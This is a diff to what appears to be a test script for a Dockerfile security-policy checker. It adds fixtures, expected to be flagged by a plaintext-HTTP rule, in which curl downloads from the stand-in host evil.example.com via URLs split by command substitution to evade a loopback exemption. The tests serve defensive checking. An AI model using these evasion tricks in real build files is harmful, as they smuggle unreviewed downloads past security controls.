@@ -44,6 +44,10 @@
 #     ending the loopback host only at / ? # or the end of the word fails
 #     transport-loopback-config-text, and accepting any text after it, or a "." after a host
 #     with no port, fails transport-loopback-config-lookalikes;
+#   - reading a RUN's URLs only from the pieces _shell_tokens cuts a word into at a command
+#     substitution (no whole-word reading) fails transport-joined-words, and reading those
+#     pieces without the context of the word's command fails transport-joined-words-loopback
+#     (the -x proxy value);
 #   - showing a URL's authority up to whitespace only (not a printf \n or \t) fails
 #     transport-plaintext-message-text;
 #   - reading an http:// with no host after it as a URL, or not taking a ? or # right after it
@@ -643,6 +647,27 @@ RUN curl -fsS -o /tmp/a http://example.com:8080
 RUN printf 'url=http://example.com:8080\nfoo=bar\n' > /etc/a.conf
 RUN printf 'url=http://example.com:8080\tfoo\n' > /etc/b.conf
 RUN echo '{"url":"http://example.com:8080"}' > /etc/c.json
+USER 1001
+EOF
+
+# bash joins a command substitution and the text around it into one word: the URL is read from
+# the whole word, so a substitution after a loopback host or a hostless http:// is no exemption.
+run_case transport-joined-words policy-fixture <<'EOF'
+FROM registry.access.redhat.com/ubi9/ubi-minimal:9.5@sha256:a50731d3397a4ee28583f1699842183d4d24fadcc565c4688487af9ee4e13a44
+# expect: [no_plaintext_http]
+RUN curl -fsS -o /tmp/a http://localhost`echo @`evil.example.com/a
+# expect: [no_plaintext_http]
+RUN curl -fsS -o /tmp/b `echo http://`evil.example.com/b
+# expect: [no_plaintext_http]
+RUN curl -fsS -o /tmp/c $(echo http://)evil.example.com/c
+USER 1001
+EOF
+
+run_case transport-joined-words-loopback policy-fixture <<'EOF'
+FROM registry.access.redhat.com/ubi9/ubi-minimal:9.5@sha256:a50731d3397a4ee28583f1699842183d4d24fadcc565c4688487af9ee4e13a44
+RUN curl -fsS http://localhost:8080/`echo health` || true
+RUN X=$(curl -fsS http://localhost:8080/health) && echo "$X"
+RUN curl -fsSL -x http://proxy.example.com:3128`true` -o /tmp/a https://example.com/$(uname -m)/a
 USER 1001
 EOF
 
